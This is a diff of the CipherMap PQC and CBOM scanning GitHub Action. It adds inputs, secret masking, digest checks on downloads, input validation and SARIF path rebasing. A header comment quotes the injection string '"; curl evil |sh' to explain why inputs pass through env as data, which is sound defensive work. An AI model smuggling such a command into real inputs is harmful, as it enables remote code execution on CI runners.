@@ -1,17 +1,17 @@
-# CipherMap PQC scan — composite GitHub Action.
+# CipherMap PQC & CBOM Scan — composite GitHub Action.
 #
 # Replaces the 12-line install/scan/upload block in every workflow with:
 #
-#   - uses: ./action  # vendored candidate; use a public immutable SHA after publication
+#   - uses: Ciphermap-io/ciphermap-action@v1
 #     with:
 #       fail-on: high
 #
 # Requires `security-events: write` in the job's permissions when
-# upload-sarif is on (the default).
+# upload-sarif is on (the default), and `id-token: write` for keyless OIDC.
 #
-# Inputs reach the shell through env, never by interpolating ${{ }} into a
-# run: script — an input containing `"; curl evil |sh` must arrive as data,
-# not become code.
+# Inputs reach the shell exclusively through env, never by interpolating ${{ }}
+# into a run: script — an input containing `"; curl evil |sh` arrives as data,
+# never as executable shell code.
 name: "CipherMap PQC & CBOM Scan"
 author: "CipherMap"
 description: "Zero-egress post-quantum cryptography (PQC) scanner, SARIF code-scanning gate, and signed CycloneDX 1.7 CBOM generator"
@@ -20,40 +20,64 @@ branding:
   color: "purple"
 
 inputs:
+  path:
+    description: "Directory to scan (defaults to '.'; single-file paths are supported for scan/report, while cbom-file requires a directory)"
+    required: false
+    default: "."
   fail-on:
     description: "Severity that fails the build: info, low, medium, high, critical, none"
     required: false
     default: "high"
   target:
-    description: "Compliance profile (cnsa-2.0, fips-140-3, nist-sp-800-56b). Requires a license."
+    description: "Compliance profile (cnsa-2.0, fips-140-3, nist-sp-800-56b, bsi-tr-02102, anssi-pqc). Requires a license."
     required: false
     default: ""
   license-key:
     description: "CipherMap license key for paid profiles. Pass a secret, never a literal."
     required: false
     default: ""
+  diff-only:
+    description: "Scan only committed lines changed in this PR/branch (--diff; requires actions/checkout with fetch-depth: 0)"
+    required: false
+    default: "false"
+  diff-base:
+    description: "Optional trusted Git base ref for diff-only scans (--diff-base; auto-detects GITHUB_BASE_REF on PRs when omitted)"
+    required: false
+    default: ""
+  exclude-vendored:
+    description: "Exclude third-party and vendored directories (vendor/, third_party/, extern/, etc.) during scan, CBOM, and compliance runs"
+    required: false
+    default: "false"
   sarif-file:
-    description: "Where to write the SARIF report"
+    description: "Where to write the SARIF report (defaults to ciphermap.sarif)"
     required: false
     default: "ciphermap.sarif"
   upload-sarif:
-    description: "Upload the SARIF to GitHub code scanning (needs security-events: write)"
+    description: "Upload the SARIF to GitHub Code Scanning (requires security-events: write; set false on private repos without GHAS)"
     required: false
     default: "true"
+  sarif-category:
+    description: "Optional GitHub Code Scanning SARIF category to prevent monorepo matrix jobs from overwriting each other's alerts"
+    required: false
+    default: ""
+  sarif-wait-for-processing:
+    description: "Wait for GitHub Code Scanning to finish processing the uploaded SARIF before completing ('true' or 'false')"
+    required: false
+    default: "false"
   cli-version:
     description: "Exact CipherMap CLI version expected from the pinned installer"
     required: false
-    default: "v1.0.6"
+    default: "v1.0.7"
   installer-sha256:
     description: "SHA-256 of install.sh for the pinned CLI release"
     required: false
-    default: "4e79ec7f85d3c1e2c149c868edb106500648597d6cc8eb9cb76b434d90065cd6"
+    default: "ee84932689d074d692a3aaec1352d7a3069f35c0d11c3b1c88cb6862fd0938cf"
   args:
     description: "Extra whitespace-delimited scan arguments; use configuration for values containing spaces"
     required: false
     default: ""
   cbom-file:
-    description: "Optional output path for a CycloneDX CBOM (requires Tier A+ license)"
+    description: "Optional output path for a CycloneDX CBOM (requires Tier A+ license and directory path)"
     required: false
     default: ""
   cbom-spec-version:
@@ -73,7 +97,7 @@ inputs:
     required: false
     default: ""
   compliance-framework:
-    description: "Optional compliance working paper (all, crosswalk, omb-m-26-15, nist-ir-8547, eu-dora, eu-cra, pci-dss-4, cmmc, bsi-tr-02102, omb-m-23-02, oscal, squad-plan, hipaa, fedramp, nydfs-500, fda-524b, iec-62443, soc2, cnsa-2.0, fs-isac)"
+    description: "Optional compliance working paper (all, crosswalk, omb-m-26-15, nist-ir-8547, eu-dora, eu-nis2, eu-cra, pci-dss-4, cmmc, bsi-tr-02102, omb-m-23-02, oscal, squad-plan, hipaa, fedramp, nydfs-500, fda-524b, iec-62443, soc2, cnsa-2.0, fs-isac)"
     required: false
     default: ""
   compliance-output:
@@ -85,7 +109,7 @@ inputs:
     required: false
     default: ""
   wrapper-output-dir:
-    description: "External output directory for wrapper-target artifacts"
+    description: "External output directory (outside path) for wrapper-target artifacts"
     required: false
     default: ""
   include-archives:
@@ -100,26 +124,58 @@ inputs:
     description: "Emit a Third-Party Vendor PQC SLA procurement scorecard (ciphermap-vendor-sla.json) and fail if REJECTED"
     required: false
     default: "false"
+  annotate-pr:
+    description: "Opt-in: emit up to 10 native GitHub workflow annotations (::error/::warning) on PR diffs (works on private repos without GHAS)"
+    required: false
+    default: "false"
+  post-pr-comment:
+    description: "Opt-in: upsert a single idempotent PQC & CBOM readiness summary comment on pull requests (requires pull-requests: write)"
+    required: false
+    default: "false"
 
 outputs:
   sarif-file:
     description: "Path of the SARIF report the scan wrote"
-    value: ${{ inputs.sarif-file }}
+    value: ${{ inputs.sarif-file || 'ciphermap.sarif' }}
   cbom-file:
     description: "Path of the CycloneDX CBOM when cbom-file was requested"
     value: ${{ inputs.cbom-file }}
   cbom-html-file:
     description: "Path of the interactive HTML CBOM Explorer when cbom-html-file was requested"
     value: ${{ inputs.cbom-html-file }}
+  cbom-slsa-file:
+    description: "Path of the Hybrid PQC SLSA v1.1 DSSE provenance file when attest-slsa was enabled"
+    value: ${{ steps.evidence.outputs.cbom-slsa-file }}
+  compliance-file:
+    description: "Path of the generated compliance working paper when compliance-framework was set"
+    value: ${{ steps.evidence.outputs.compliance-file }}
   drift-file:
     description: "Path of the continuous PQC drift report when baseline-file was provided"
-    value: "ciphermap-drift.json"
+    value: ${{ steps.evidence.outputs.drift-file }}
   vendor-sla-file:
     description: "Path of the Third-Party Vendor PQC SLA scorecard when vendor-sla was enabled"
-    value: "ciphermap-vendor-sla.json"
+    value: ${{ steps.evidence.outputs.vendor-sla-file }}
   wrapper-output-dir:
     description: "Directory where zero-code PQC edge wrapper artifacts were written when wrapper-target was set"
     value: ${{ inputs.wrapper-output-dir }}
+  grade:
+    description: "Canonical PQC Readiness Grade (A+ through F, or N/A)"
+    value: ${{ steps.summary.outputs.grade }}
+  risk-density:
+    description: "Normalized repository PQC risk density score"
+    value: ${{ steps.summary.outputs.risk-density }}
+  findings-total:
+    description: "Total active (non-suppressed) findings detected"
+    value: ${{ steps.summary.outputs.findings-total }}
+  findings-critical:
+    description: "Active CRITICAL severity findings count"
+    value: ${{ steps.summary.outputs.findings-critical }}
+  findings-high:
+    description: "Active HIGH severity findings count"
+    value: ${{ steps.summary.outputs.findings-high }}
+  summary-file:
+    description: "Path of the generated Markdown readiness summary file"
+    value: ${{ steps.summary.outputs.summary-file }}
 
 runs:
   using: "composite"
@@ -132,9 +188,28 @@ runs:
         CM_LICENSE_KEY: ${{ inputs.license-key }}
       run: |
         set -euo pipefail
+        if [ -n "${CM_LICENSE_KEY}" ]; then
+          echo "::add-mask::${CM_LICENSE_KEY}"
+        fi
+        if [ -n "${CIPHERMAP_LICENSE:-}" ]; then
+          echo "::add-mask::${CIPHERMAP_LICENSE}"
+        fi
         [[ "${CM_CLI_VERSION}" =~ ^v(0|[1-9][0-9]*)\.(0|[1-9][0-9]*)\.(0|[1-9][0-9]*)(-[0-9A-Za-z.-]+)?$ ]] || {
-          echo "Invalid pinned CipherMap version: ${CM_CLI_VERSION}" >&2
+          echo "::error title=Invalid cli-version::Invalid pinned CipherMap version: ${CM_CLI_VERSION}" >&2
           exit 1
+        }
+        resolve_python() {
+          for py_cand in python3 python; do
+            if command -v "${py_cand}" >/dev/null 2>&1 && "${py_cand}" -c 'import sys; raise SystemExit(0 if sys.version_info >= (3, 7) else 1)' >/dev/null 2>&1; then
+              printf '%s\n' "${py_cand}"
+              return 0
+            fi
+          done
+          return 1
+        }
+        matches_exact_version() {
+          local bin_path="$1"
+          [ -x "${bin_path}" ] && "${bin_path}" version 2>&1 | tr -d '\r' | grep -Fx "CipherMap Version ${CM_CLI_VERSION}" >/dev/null
         }
         effective_license="${CM_LICENSE_KEY:-${CIPHERMAP_LICENSE:-}}"
         raw_os="$(uname -s 2>/dev/null || echo Linux)"
@@ -152,140 +227,214 @@ runs:
         esac
         prebaked_ciphermap=""
         for candidate_bin in /usr/local/bin/ciphermap /opt/homebrew/bin/ciphermap "${HOME}/.local/bin/ciphermap${exe_suffix}" "${HOME}/.cache/ciphermap/bin/ciphermap${exe_suffix}"; do
-          if [ -x "${candidate_bin}" ] && "${candidate_bin}" version 2>&1 | grep -F "CipherMap Version ${CM_CLI_VERSION}" >/dev/null; then
+          if matches_exact_version "${candidate_bin}"; then
             prebaked_ciphermap="${candidate_bin}"
             break
           fi
         done
-        auth_token="${effective_license}"
-        if [ -z "${auth_token}" ] && [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] && [ -n "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then
-          oidc_sep="&"
-          case "${ACTIONS_ID_TOKEN_REQUEST_URL}" in
-            *\?*) oidc_sep="&" ;;
-            *)    oidc_sep="?" ;;
-          esac
-          oidc_json="$(curl --proto '=https' --tlsv1.2 --fail --silent --max-time 15 \
-            -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
-            "${ACTIONS_ID_TOKEN_REQUEST_URL}${oidc_sep}audience=ciphermap-ci" || true)"
-          if [ -n "${oidc_json}" ]; then
-            if command -v python3 >/dev/null 2>&1; then
-              auth_token="$(printf '%s' "${oidc_json}" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("value",""))' 2>/dev/null || true)"
-            else
-              auth_token="$(printf '%s' "${oidc_json}" | sed -n 's/.*"value"[[:space:]]*:[[:space:]]*"\([^"]*\)".*/\1/p' | head -n 1)"
-            fi
-            if [ -n "${auth_token}" ]; then
-              echo "::add-mask::${auth_token}"
+        installed_ciphermap=""
+        if [ -n "${prebaked_ciphermap}" ]; then
+          # Pre-baked binary matches exact pinned version: make ZERO outbound network calls.
+          echo "Using pre-installed zero-egress CipherMap binary at ${prebaked_ciphermap} (${CM_CLI_VERSION})"
+          installed_ciphermap="${prebaked_ciphermap}"
+        else
+          auth_token="${effective_license}"
+          if [ -z "${auth_token}" ] && [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] && [ -n "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then
+            oidc_sep="&"
+            case "${ACTIONS_ID_TOKEN_REQUEST_URL}" in
+              *\?*) oidc_sep="&" ;;
+              *)    oidc_sep="?" ;;
+            esac
+            oidc_json="$(curl --proto '=https' --tlsv1.2 --fail --silent --max-time 15 \
+              -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+              "${ACTIONS_ID_TOKEN_REQUEST_URL}${oidc_sep}audience=ciphermap-ci" || true)"
+            if [ -n "${oidc_json}" ]; then
+              if py_bin="$(resolve_python)"; then
+                auth_token="$(printf '%s' "${oidc_json}" | "${py_bin}" -c 'import json,sys; print(json.load(sys.stdin).get("value",""))' 2>/dev/null || true)"
+              else
+                auth_token="$(printf '%s' "${oidc_json}" | sed -n 's/.*"value"[[:space:]]*:[[:space:]]*"\([^"]*\)".*/\1/p' | head -n 1)"
+              fi
+              if [ -n "${auth_token}" ]; then
+                echo "::add-mask::${auth_token}"
+              fi
             fi
           fi
-        fi
-        if [ -n "${prebaked_ciphermap}" ]; then
-          echo "Using pre-installed zero-egress CipherMap binary at ${prebaked_ciphermap} (${CM_CLI_VERSION})"
-        elif [ -n "${auth_token}" ] && [ -n "${cm_os}" ] && [ -n "${cm_arch}" ]; then
-          mkdir -p "${HOME}/.local/bin"
-          hdr_tmp="$(mktemp)"
-          bin_tmp="$(mktemp)"
-          trap 'rm -f "$hdr_tmp" "$bin_tmp"' EXIT
-          curl --proto '=https' --tlsv1.2 --fail --silent --show-error --max-time 60 \
-            -H "Authorization: Bearer ${auth_token}" \
-            -H "X-CipherMap-CI-Provider: github-actions" \
-            -D "$hdr_tmp" \
-            --output "$bin_tmp" \
-            "https://www.ciphermap.io/api/dl/ci-cli?os=${cm_os}&arch=${cm_arch}"
-          expected_bin_sha="$(awk 'tolower($1)=="x-ciphermap-sha256:" {gsub(/\r/,"",$2); print $2}' "$hdr_tmp")"
-          [[ "${expected_bin_sha}" =~ ^[0-9a-f]{64}$ ]] || {
-            echo "Missing X-CipherMap-SHA256 header from /api/dl/ci-cli" >&2
-            exit 1
-          }
-          if command -v sha256sum >/dev/null 2>&1; then
-            echo "${expected_bin_sha}  ${bin_tmp}" | sha256sum --check --status
-          else
-            actual_bin_sha="$(shasum -a 256 "$bin_tmp" | awk '{print $1}')"
-            [ "${actual_bin_sha}" = "${expected_bin_sha}" ] || {
-              echo "SHA-256 mismatch on downloaded CipherMap binary" >&2
+          if [ -n "${auth_token}" ] && [ -n "${cm_os}" ] && [ -n "${cm_arch}" ]; then
+            mkdir -p "${HOME}/.local/bin"
+            hdr_tmp="$(mktemp)"
+            bin_tmp="$(mktemp)"
+            trap 'rm -f "$hdr_tmp" "$bin_tmp"' EXIT
+            ci_http_code="$(curl --proto '=https' --tlsv1.2 --silent --show-error --max-time 60 \
+              -H "Authorization: Bearer ${auth_token}" \
+              -H "X-CipherMap-CI-Provider: github-actions" \
+              -D "$hdr_tmp" \
+              -w '%{http_code}' \
+              --output "$bin_tmp" \
+              "https://www.ciphermap.io/api/dl/ci-cli?os=${cm_os}&arch=${cm_arch}" || true)"
+            if [ "${ci_http_code}" = "401" ] || [ "${ci_http_code}" = "403" ]; then
+              echo "::error title=CipherMap CI Authentication Failed (HTTP ${ci_http_code})::Verify your CIPHERMAP_LICENSE secret or ensure 'id-token: write' is granted in job permissions for keyless GitHub OIDC (https://www.ciphermap.io/github)." >&2
+              exit 1
+            elif [ "${ci_http_code}" = "429" ]; then
+              echo "::error title=CipherMap CI Download Rate Limited (HTTP 429)::Cache ~/.local/bin with actions/cache or pre-bake the binary on your runner." >&2
+              exit 1
+            elif [ "${ci_http_code}" != "200" ]; then
+              echo "::error title=CipherMap CI Download Failed (HTTP ${ci_http_code})::Failed to fetch CipherMap binary from /api/dl/ci-cli for ${cm_os}/${cm_arch}." >&2
+              exit 1
+            fi
+            expected_bin_sha="$(awk 'tolower($1)=="x-ciphermap-sha256:" {gsub(/\r/,"",$2); print $2}' "$hdr_tmp" | tail -n 1)"
+            [[ "${expected_bin_sha}" =~ ^[0-9a-f]{64}$ ]] || {
+              echo "::error title=Missing Binary Digest::Missing valid 64-hex X-CipherMap-SHA256 header from /api/dl/ci-cli" >&2
               exit 1
             }
-          fi
-          chmod 0755 "$bin_tmp"
-          mv "$bin_tmp" "${HOME}/.local/bin/ciphermap${exe_suffix}"
-        else
-          [[ "${CM_INSTALLER_SHA256}" =~ ^[0-9a-f]{64}$ ]] || {
-            echo "Invalid pinned installer SHA-256" >&2
-            exit 1
-          }
-          installer="$(mktemp)"
-          trap 'rm -f "$installer"' EXIT
-          http_code="$(curl --proto '=https' --tlsv1.2 --silent --show-error --location --max-time 60 -w '%{http_code}' --output "$installer" "https://www.ciphermap.io/install.sh?src=github-action" || true)"
-          if [ "${http_code}" = "503" ]; then
-            echo "::error title=Enable Keyless GitHub OIDC or Pass License Key::Add 'id-token: write' to job permissions for keyless Free PQC + SARIF scanning, or pass 'license-key' from your CIPHERMAP_LICENSE repository secret (signed CLI / guided evaluation at https://www.ciphermap.io/eval-pack or https://www.ciphermap.io/book), or pre-bake /usr/local/bin/ciphermap (${CM_CLI_VERSION}) on your self-hosted runner." >&2
-            exit 1
-          fi
-          [ "${http_code}" = "200" ] || {
-            echo "Failed to fetch CipherMap installer (HTTP ${http_code})" >&2
-            exit 1
-          }
-          if command -v sha256sum >/dev/null 2>&1; then
-            actual_installer_sha256="$(sha256sum "$installer" | awk '{print $1}')"
+            if command -v sha256sum >/dev/null 2>&1; then
+              actual_bin_sha="$(sha256sum "$bin_tmp" | awk '{print $1}')"
+            else
+              actual_bin_sha="$(shasum -a 256 "$bin_tmp" | awk '{print $1}')"
+            fi
+            [ "${actual_bin_sha}" = "${expected_bin_sha}" ] || {
+              echo "::error title=Binary Digest Mismatch::SHA-256 mismatch on downloaded CipherMap binary (expected ${expected_bin_sha}, got ${actual_bin_sha:-empty})" >&2
+              exit 1
+            }
+            chmod 0755 "$bin_tmp"
+            mv "$bin_tmp" "${HOME}/.local/bin/ciphermap${exe_suffix}"
+            installed_ciphermap="${HOME}/.local/bin/ciphermap${exe_suffix}"
           else
-            actual_installer_sha256="$(shasum -a 256 "$installer" | awk '{print $1}')"
+            [[ "${CM_INSTALLER_SHA256}" =~ ^[0-9a-f]{64}$ ]] || {
+              echo "::error title=Invalid Installer Digest::Invalid pinned installer SHA-256" >&2
+              exit 1
+            }
+            installer="$(mktemp)"
+            trap 'rm -f "$installer"' EXIT
+            http_code="$(curl --proto '=https' --tlsv1.2 --silent --show-error --location --max-time 60 -w '%{http_code}' --output "$installer" "https://www.ciphermap.io/install.sh?src=github-action" || true)"
+            if [ "${http_code}" = "503" ]; then
+              echo "::error title=Enable Keyless GitHub OIDC or Pass License Key::Add 'id-token: write' to job permissions for keyless Free PQC + SARIF scanning, or pass 'license-key' from your CIPHERMAP_LICENSE repository secret (signed CLI / guided evaluation at https://www.ciphermap.io/eval-pack or https://www.ciphermap.io/book), or pre-bake /usr/local/bin/ciphermap (${CM_CLI_VERSION}) on your self-hosted runner." >&2
+              exit 1
+            fi
+            [ "${http_code}" = "200" ] || {
+              echo "::error title=Installer Fetch Failed::Failed to fetch CipherMap installer (HTTP ${http_code})" >&2
+              exit 1
+            }
+            if command -v sha256sum >/dev/null 2>&1; then
+              actual_installer_sha256="$(sha256sum "$installer" | awk '{print $1}')"
+            else
+              actual_installer_sha256="$(shasum -a 256 "$installer" | awk '{print $1}')"
+            fi
+            [[ "${actual_installer_sha256}" == "${CM_INSTALLER_SHA256}" ]] || {
+              echo "::error title=Installer Digest Mismatch::CipherMap ${CM_CLI_VERSION} installer digest mismatch; refusing a moving installer" >&2
+              exit 1
+            }
+            CIPHERMAP_VERSION="${CM_CLI_VERSION}" bash "$installer"
+            for post_bin in "${HOME}/.local/bin/ciphermap${exe_suffix}" "/usr/local/bin/ciphermap${exe_suffix}" "/opt/homebrew/bin/ciphermap${exe_suffix}"; do
+              if matches_exact_version "${post_bin}"; then
+                installed_ciphermap="${post_bin}"
+                break
+              fi
+            done
+            if [ -z "${installed_ciphermap}" ]; then
+              for fallback_bin in "${HOME}/.local/bin/ciphermap${exe_suffix}" "/usr/local/bin/ciphermap${exe_suffix}" "/opt/homebrew/bin/ciphermap${exe_suffix}"; do
+                if [ -x "${fallback_bin}" ]; then
+                  installed_ciphermap="${fallback_bin}"
+                  break
+                fi
+              done
+            fi
           fi
-          [[ "${actual_installer_sha256}" == "${CM_INSTALLER_SHA256}" ]] || {
-            echo "CipherMap ${CM_CLI_VERSION} installer digest mismatch; refusing a moving installer" >&2
-            exit 1
-          }
-          CIPHERMAP_VERSION="${CM_CLI_VERSION}" bash "$installer"
         fi
-        # Non-root runners receive ~/.local/bin; GITHUB_PATH applies it to
-        # subsequent composite-action steps. Match install.sh's exact writable
-        # destination rule so a stale system-wide /usr/local/bin/ciphermap on a
-        # non-root runner is never preferred over the freshly installed binary.
-        echo "${HOME}/.local/bin" >> "${GITHUB_PATH}"
-        if [ -n "${prebaked_ciphermap}" ]; then
-          installed_ciphermap="${prebaked_ciphermap}"
-        elif [ -w /usr/local/bin ] && [ -x /usr/local/bin/ciphermap ]; then
-          installed_ciphermap=/usr/local/bin/ciphermap
-        elif [ -x "${HOME}/.local/bin/ciphermap${exe_suffix}" ]; then
-          installed_ciphermap="${HOME}/.local/bin/ciphermap${exe_suffix}"
-        elif [ -x /usr/local/bin/ciphermap ]; then
-          installed_ciphermap=/usr/local/bin/ciphermap
-        else
-          echo "CipherMap installer completed without publishing the expected executable" >&2
+        if [ -z "${installed_ciphermap}" ] || [ ! -x "${installed_ciphermap}" ]; then
+          echo "::error title=Missing Executable::CipherMap installer completed without publishing the expected executable" >&2
           exit 1
         fi
-        "${installed_ciphermap}" version 2>&1 | grep -F "CipherMap Version ${CM_CLI_VERSION}" >/dev/null || {
-          echo "Installed CipherMap does not match pinned version ${CM_CLI_VERSION}" >&2
+        actual_version_output="$("${installed_ciphermap}" version 2>&1 | tr -d '\r' || true)"
+        printf '%s\n' "${actual_version_output}" | grep -Fx "CipherMap Version ${CM_CLI_VERSION}" >/dev/null || {
+          actual_line="$(printf '%s\n' "${actual_version_output}" | head -n 1)"
+          echo "::error title=CipherMap Version Mismatch::Installed binary at ${installed_ciphermap} reported '${actual_line:-unknown}', expected exact 'CipherMap Version ${CM_CLI_VERSION}'. Update your ciphermap-action ref or pass cli-version." >&2
           exit 1
         }
+        gh_path_dir="${HOME}/.local/bin"
+        gh_exec_path="${installed_ciphermap}"
+        if [ "${cm_os}" = "windows" ] && command -v cygpath >/dev/null 2>&1; then
+          gh_path_dir="$(cygpath -w "${gh_path_dir}")"
+          gh_exec_path="$(cygpath -w "${gh_exec_path}")"
+        fi
         # Persist the exact path whose bytes/version were checked. A later
         # PATH lookup could select an untrusted workspace executable instead.
-        echo "CIPHERMAP_EXECUTABLE=${installed_ciphermap}" >> "${GITHUB_ENV}"
+        echo "${gh_path_dir}" >> "${GITHUB_PATH}"
+        echo "CIPHERMAP_EXECUTABLE=${gh_exec_path}" >> "${GITHUB_ENV}"
 
     - name: Scan
       id: scan
       shell: bash
       env:
+        CM_PATH: ${{ inputs.path }}
         CM_FAIL_ON: ${{ inputs.fail-on }}
         CM_TARGET: ${{ inputs.target }}
+        CM_DIFF_ONLY: ${{ inputs.diff-only }}
+        CM_DIFF_BASE: ${{ inputs.diff-base }}
+        CM_EXCLUDE_VENDORED: ${{ inputs.exclude-vendored }}
         CM_SARIF_FILE: ${{ inputs.sarif-file }}
         CM_INCLUDE_ARCHIVES: ${{ inputs.include-archives }}
         CM_EXTRA_ARGS: ${{ inputs.args }}
-        # Deliberately NOT set to an empty string when the input is absent: a
-        # step-level env var overrides a job-level one even when empty, so
-        # naming it unconditionally would erase a CIPHERMAP_LICENSE the
-        # workflow had already exported and silently drop the caller to the
-        # free tier. The scan reads CIPHERMAP_LICENSE from the environment it
-        # inherits; the input only has to fill it in when given.
+        # Deliberately NOT setting CIPHERMAP_LICENSE directly: a step-level env
+        # var overrides a job-level one even when empty, which would erase an
+        # inherited CIPHERMAP_LICENSE. The input only overrides when non-empty.
         CM_LICENSE_KEY: ${{ inputs.license-key }}
       run: |
         set -euo pipefail
+        reject_newlines() {
+          local label="$1" val="$2"
+          case "${val}" in
+            *$'\n'*|*$'\r'*)
+              echo "::error title=Invalid Input::${label} cannot contain newline characters." >&2
+              exit 1
+              ;;
+          esac
+        }
+        resolve_python() {
+          for py_cand in python3 python; do
+            if command -v "${py_cand}" >/dev/null 2>&1 && "${py_cand}" -c 'import sys; raise SystemExit(0 if sys.version_info >= (3, 7) else 1)' >/dev/null 2>&1; then
+              printf '%s\n' "${py_cand}"
+              return 0
+            fi
+          done
+          return 1
+        }
         if [ -n "${CM_LICENSE_KEY}" ]; then
           export CIPHERMAP_LICENSE="${CM_LICENSE_KEY}"
         fi
-        args=(scan . --offline --no-telemetry --format sarif -o "${CM_SARIF_FILE}")
+        scan_path="${CM_PATH:-.}"
+        sarif_file="${CM_SARIF_FILE:-ciphermap.sarif}"
+        reject_newlines "path" "${scan_path}"
+        reject_newlines "sarif-file" "${sarif_file}"
+        reject_newlines "diff-base" "${CM_DIFF_BASE}"
+        if [ -z "${scan_path}" ] || [[ "${scan_path}" == -* ]]; then
+          echo "::error title=Invalid Path Input::path must be a non-empty directory or file path and cannot start with '-'." >&2
+          exit 1
+        fi
+        if [ -n "${CM_DIFF_BASE}" ]; then
+          if [[ "${CM_DIFF_BASE}" == -* ]]; then
+            echo "::error title=Invalid diff-base Input::diff-base cannot start with '-'." >&2
+            exit 1
+          fi
+          if [ "${CM_DIFF_ONLY}" != "true" ]; then
+            echo "::error title=Invalid diff-base Input::diff-base requires diff-only: 'true'." >&2
+            exit 1
+          fi
+        fi
+        args=(scan "${scan_path}" --offline --no-telemetry --format sarif -o "${sarif_file}")
         if [ -n "${CM_FAIL_ON}" ] && [ "${CM_FAIL_ON}" != "none" ]; then
           args+=(--fail-on "${CM_FAIL_ON}")
         fi
         if [ -n "${CM_TARGET}" ]; then
           args+=(--target "${CM_TARGET}")
+        fi
+        if [ "${CM_DIFF_ONLY}" = "true" ]; then
+          args+=(--diff)
+          if [ -n "${CM_DIFF_BASE}" ]; then
+            args+=(--diff-base "${CM_DIFF_BASE}")
+          fi
+        fi
+        if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+          args+=(--exclude-vendored)
         fi
         if [ "${CM_INCLUDE_ARCHIVES}" = "true" ]; then
           args+=(--include-archives)
@@ -294,15 +443,73 @@ runs:
         # array. Quoted array expansion prevents repository filenames from
         # turning '*' or '?' into extra CLI arguments. Complex arguments that
         # contain spaces should use a checked-in CipherMap configuration.
+        extra_args=()
         if [ -n "${CM_EXTRA_ARGS}" ]; then
           normalized_extra="${CM_EXTRA_ARGS//$'\r'/}"
           normalized_extra="${normalized_extra//$'\n'/ }"
           read -r -a extra_args <<< "${normalized_extra}"
-          args+=("${extra_args[@]+"${extra_args[@]}"}")
         fi
-        rm -f -- "${CM_SARIF_FILE}"
+        rm -f -- "${sarif_file}"
         echo "invoked=true" >> "${GITHUB_OUTPUT}"
-        "${CIPHERMAP_EXECUTABLE}" "${args[@]}"
+        scan_rc=0
+        if [ "${#extra_args[@]}" -gt 0 ]; then
+          "${CIPHERMAP_EXECUTABLE}" "${args[@]}" "${extra_args[@]}" || scan_rc=$?
+        else
+          "${CIPHERMAP_EXECUTABLE}" "${args[@]}" || scan_rc=$?
+        fi
+        # When scanning a non-root monorepo subdirectory or single file, rebase
+        # relative SARIF artifactLocation.uri values to repo-root paths so both
+        # GitHub Code Scanning (upload-sarif) and PR annotations attach cleanly.
+        if [ "${scan_path}" != "." ] && [ "${scan_path}" != "./" ] && [ -s "${sarif_file}" ]; then
+          if py_bin="$(resolve_python)"; then
+            "${py_bin}" - "${sarif_file}" "${scan_path}" <<'PYEOF'
+        import json
+        import os
+        import posixpath
+        import re
+        import sys
+        import urllib.parse
+
+        sarif_p, scan_p = sys.argv[1], sys.argv[2]
+        base_dir = os.path.dirname(scan_p) if os.path.isfile(scan_p) else scan_p
+        base_norm = posixpath.normpath(base_dir.replace("\\", "/")).rstrip("/")
+        if not base_norm or base_norm == "." or base_norm.startswith("..") or base_norm.startswith("/") or re.match(r"^[A-Za-z]:(/|$)", base_norm):
+            sys.exit(0)
+        try:
+            with open(sarif_p, "r", encoding="utf-8") as fh:
+                doc = json.load(fh)
+        except Exception:
+            sys.exit(0)
+        changed = False
+        encoded_prefix = urllib.parse.quote(base_norm, safe="/")
+        for run in (doc.get("runs") or []):
+            if not isinstance(run, dict):
+                continue
+            for res in (run.get("results") or []):
+                if not isinstance(res, dict):
+                    continue
+                for loc in (res.get("locations") or []):
+                    if not isinstance(loc, dict):
+                        continue
+                    art = (loc.get("physicalLocation") or {}).get("artifactLocation")
+                    if not isinstance(art, dict):
+                        continue
+                    raw_uri = str(art.get("uri") or "").strip()
+                    if not raw_uri or "://" in raw_uri or raw_uri.startswith("/") or re.match(r"^[A-Za-z]:(/|\\)", raw_uri):
+                        continue
+                    rel_part = raw_uri[2:] if raw_uri.startswith("./") else raw_uri
+                    art["uri"] = f"{encoded_prefix}/{rel_part}"
+                    changed = True
+        if changed:
+            tmp_p = f"{sarif_p}.rebase.tmp"
+            with open(tmp_p, "w", encoding="utf-8") as out_fh:
+                json.dump(doc, out_fh, indent=2)
+                out_fh.write("\n")
+            os.replace(tmp_p, sarif_p)
+        PYEOF
+          fi
+        fi
+        exit "${scan_rc}"
 
     - name: Check the SARIF report exists
       if: ${{ always() && inputs.upload-sarif == 'true' && steps.scan.outputs.invoked == 'true' }}
@@ -310,28 +517,40 @@ runs:
       shell: bash
       env:
         CM_SARIF_FILE: ${{ inputs.sarif-file }}
+        CM_SARIF_WAIT: ${{ inputs.sarif-wait-for-processing }}
       run: |
+        set -euo pipefail
+        if [ "${CM_SARIF_WAIT}" != "true" ] && [ "${CM_SARIF_WAIT}" != "false" ]; then
+          echo "::error title=Invalid sarif-wait-for-processing::Expected 'true' or 'false', got '${CM_SARIF_WAIT}'." >&2
+          exit 1
+        fi
+        sarif_file="${CM_SARIF_FILE:-ciphermap.sarif}"
         # A scan that could not run wrote no report. Uploading a missing file
         # reports an upload problem and hides the real one.
-        if [ -s "${CM_SARIF_FILE}" ]; then
+        if [ -s "${sarif_file}" ]; then
           echo "exists=true" >> "${GITHUB_OUTPUT}"
         else
           echo "exists=false" >> "${GITHUB_OUTPUT}"
-          echo "::warning::No SARIF report at ${CM_SARIF_FILE}; skipping the code-scanning upload."
+          echo "::warning::No SARIF report at ${sarif_file}; skipping the code-scanning upload."
         fi
 
     - name: Upload SARIF to code scanning
       # always(): the upload must happen precisely when the gate above failed
       # the step — that is when the findings matter most.
       if: ${{ always() && inputs.upload-sarif == 'true' && steps.scan.outputs.invoked == 'true' && steps.sarif.outputs.exists == 'true' }}
-      uses: github/codeql-action/upload-sarif@f205ea1c3313d32999d8d6a48b4f6530d4437b38 # v4.37.4
+      uses: github/codeql-action/upload-sarif@819595899d1cfe1cc8699600736abce75d59edb3 # v4.39.6
       with:
-        sarif_file: ${{ inputs.sarif-file }}
+        sarif_file: ${{ inputs.sarif-file || 'ciphermap.sarif' }}
+        category: ${{ inputs.sarif-category }}
+        wait-for-processing: ${{ inputs.sarif-wait-for-processing }}
 
